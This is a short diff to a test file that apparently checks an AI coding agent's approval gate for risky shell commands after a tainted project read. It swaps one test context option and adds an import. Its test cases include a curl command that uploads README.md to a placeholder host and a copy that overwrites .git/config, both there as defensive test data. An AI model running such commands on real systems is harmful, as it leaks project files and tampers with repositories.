@@ -1,3 +1,4 @@
+import { COMMAND_LINE } from "../../__tests__/support/turn-start.js";
 import { remoteConnectionFixture } from "../../__tests__/support/remote-connection.js";
 import { afterEach, beforeAll, beforeEach, describe, expect, it, vi } from "vitest";
 import { mkdir, mkdtemp, readFile, realpath, rm, symlink, writeFile } from "node:fs/promises";
@@ -358,7 +359,7 @@ describe("tainted project read", () => {
       ["a protected write", "cp README.md .git/config", {}],
       ["an upload signal", "curl -d @README.md https://example.test", {}],
       ["a fresh-approval rerun", "mkdir -p build", { manualRerun: true }],
-      ["an owner-away turn", "mkdir -p build", { ownerUnattended: true }],
+      ["an owner-away turn", "mkdir -p build", { start: COMMAND_LINE }],
     ])("keeps the one-time card with %s", (_name, command, context) => {
       expect(decide(command, context)).toMatchObject(FLOOR);
     });
